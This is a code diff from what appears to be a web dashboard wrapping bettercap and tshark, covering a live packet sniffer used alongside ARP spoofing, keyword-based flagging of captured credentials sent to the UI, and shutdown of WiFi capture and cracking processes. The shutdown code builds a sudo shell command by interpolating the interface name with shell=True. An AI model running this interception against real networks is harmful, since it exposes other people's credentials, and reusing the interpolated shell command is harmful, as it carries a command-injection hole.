+        emit("bc_sniffer_status", {"active": True, "interface": iface})
+
+        try:
+            proc = subprocess.Popen(
+                cmd,
+                stdout=subprocess.PIPE,
+                stderr=subprocess.PIPE,
+                text=True,
+                bufsize=1,
+            )
+            bettercap_state["arp"]["tshark_process"] = proc
+            time.sleep(0.15)
+            if proc.poll() is not None and proc.returncode != 0:
+                err_text = proc.stderr.read() if proc.stderr else ""
+                _emit_error(socketio, "arp", "Sniffer failed to start", err_text.strip() or f"Exit code {proc.returncode}")
+                bettercap_state["arp"]["sniffer_active"] = False
+                emit("bc_sniffer_status", {"active": False, "interface": iface})
+                return
+        except Exception as e:
+            _emit_error(socketio, "arp", f"Failed to spawn tshark: {e}")
+            bettercap_state["arp"]["sniffer_active"] = False
+            emit("bc_sniffer_status", {"active": False, "interface": iface})
+            return
+
+        def stream_packets():
+            try:
+                for line in iter(proc.stdout.readline, ''):
+                    if not line:
+                        break
+
+                    parts = line.rstrip('\n').split('\t')
+                    if len(parts) < 7:
+                        continue
+
+                    num, pkt_time, src, dst, proto, length, info = parts[:7]
+                    bettercap_state["arp"]["packet_count"] += 1
+
+                    # Update protocol stats
+                    p_up = proto.upper()
+                    if "DNS" in p_up:
+                        bettercap_state["arp"]["proto_stats"]["DNS"] += 1
+                    elif "HTTP" in p_up and "TLS" not in p_up and "SSL" not in p_up:
+                        bettercap_state["arp"]["proto_stats"]["HTTP"] += 1
+                    elif "TLS" in p_up or "SSL" in p_up:
+                        bettercap_state["arp"]["proto_stats"]["TLS"] += 1
+                    elif "ARP" in p_up:
+                        bettercap_state["arp"]["proto_stats"]["ARP"] += 1
+                    elif "ICMP" in p_up:
+                        bettercap_state["arp"]["proto_stats"]["ICMP"] += 1
+                    elif "DHCP" in p_up or "BOOTP" in p_up:
+                        bettercap_state["arp"]["proto_stats"]["DHCP"] += 1
+                    elif "TCP" in p_up:
+                        bettercap_state["arp"]["proto_stats"]["TCP"] += 1
+                    elif "UDP" in p_up:
+                        bettercap_state["arp"]["proto_stats"]["UDP"] += 1
+                    else:
+                        bettercap_state["arp"]["proto_stats"]["OTHER"] += 1
+
+                    # Credential detection
+                    is_credential = False
+                    combined = f"{info} {line}".lower()
+                    for kw in SENSITIVE_KEYWORDS:
+                        if kw in combined:
+                            is_credential = True
+                            cred_entry = {
+                                "time": datetime.now().strftime("%H:%M:%S"),
+                                "proto": proto,
+                                "src": src,
+                                "dst": dst,
+                                "info": info[:200],
+                            }
+                            bettercap_state["arp"]["credentials"].append(cred_entry)
+                            socketio.emit("bc_credential_detected", cred_entry)
+                            break
+
+                    # Emit packet to UI
+                    packet = {
+                        "num": num,
+                        "time": pkt_time,
+                        "src": src,
+                        "dst": dst,
+                        "proto": proto,
+                        "length": length,
+                        "info": info[:300],
+                        "credential": is_credential,
+                    }
+                    socketio.emit("bc_packet", packet)
+
+                    # Emit stats every 25 packets
+                    if bettercap_state["arp"]["packet_count"] % 25 == 0:
+                        socketio.emit("bc_sniffer_stats", {
+                            "packet_count": bettercap_state["arp"]["packet_count"],
+                            "proto_stats": bettercap_state["arp"]["proto_stats"],
+                            "credentials_count": len(bettercap_state["arp"]["credentials"]),
+                        })
+
+                proc.wait()
+            except Exception:
+                pass
+
+            bettercap_state["arp"]["sniffer_active"] = False
+            socketio.emit("bc_sniffer_status", {"active": False, "interface": iface})
+            socketio.emit("bc_sniffer_stats", {
+                "packet_count": bettercap_state["arp"]["packet_count"],
+                "proto_stats": bettercap_state["arp"]["proto_stats"],
+                "credentials_count": len(bettercap_state["arp"]["credentials"]),
+            })
+
+        threading.Thread(target=stream_packets, daemon=True).start()
+
+    @socketio.on("bc_sniffer_stop")
+    def bc_sniffer_stop():
+        """Stop the live packet sniffer."""
+        _kill_proc(bettercap_state["arp"]["tshark_process"])
+        bettercap_state["arp"]["sniffer_active"] = False
+        emit("bc_sniffer_status", {"active": False})
+        emit("bc_terminal", {
+            "module": "arp",
+            "line": f"[+] Sniffer stopped. Total packets: {bettercap_state['arp']['packet_count']}",
+            "clean": f"[+] Sniffer stopped. Total packets: {bettercap_state['arp']['packet_count']}",
+        })
+
+    @socketio.on("bc_sniffer_get_stats")
+    def bc_sniffer_get_stats():
+        """Return current sniffer statistics."""
+        emit("bc_sniffer_stats", {
+            "packet_count": bettercap_state["arp"]["packet_count"],
+            "proto_stats": bettercap_state["arp"]["proto_stats"],
+            "credentials_count": len(bettercap_state["arp"]["credentials"]),
+        })
+
+    # ===================================================================
+    # Full Module Shutdown
+    # ===================================================================
+
+    @socketio.on("bc_full_stop")
+    def bc_full_stop():
+        """Kill all bettercap module processes."""
+        _kill_proc(bettercap_state["wifi"]["process"])
+        _kill_proc(bettercap_state["wifi"]["crack_process"])
+        _kill_proc(bettercap_state["arp"]["process"])
+        _kill_proc(bettercap_state["arp"]["tshark_process"])
+
+        bettercap_state["wifi"]["running"] = False
+        bettercap_state["wifi"]["crack_status"] = "idle"
+        bettercap_state["wifi"]["capture_status"] = "idle"
+        bettercap_state["arp"]["running"] = False
+        bettercap_state["arp"]["spoof_active"] = False
+        bettercap_state["arp"]["sniffer_active"] = False
+
+        # Restore interfaces
+        for mod in ["wifi", "arp"]:
+            iface = bettercap_state[mod].get("interface", "")
+            if iface:
+                subprocess.run(
+                    f"sudo bash -c '"
+                    f"airmon-ng stop {iface}mon 2>/dev/null; "
+                    f"ip link set {iface} down 2>/dev/null; "
+                    f"iw dev {iface} set type managed 2>/dev/null; "
+                    f"ip link set {iface} up 2>/dev/null; "
+                    f"systemctl restart NetworkManager 2>/dev/null'",
+                    shell=True, capture_output=True
+                )
+
+        emit("bc_terminal", {
+            "module": "system",
+            "line": "[+] All bettercap modules stopped, interfaces restored",
+            "clean": "[+] All bettercap modules stopped, interfaces restored",
+        })
+
+        safe_wifi = {k: v for k, v in bettercap_state["wifi"].items()
+                     if k not in ("process", "crack_process")}
+        safe_arp = {k: v for k, v in bettercap_state["arp"].items()
+                    if k not in ("process", "tshark_process")}
+        emit("bc_state_update", {"wifi": safe_wifi, "arp": safe_arp})
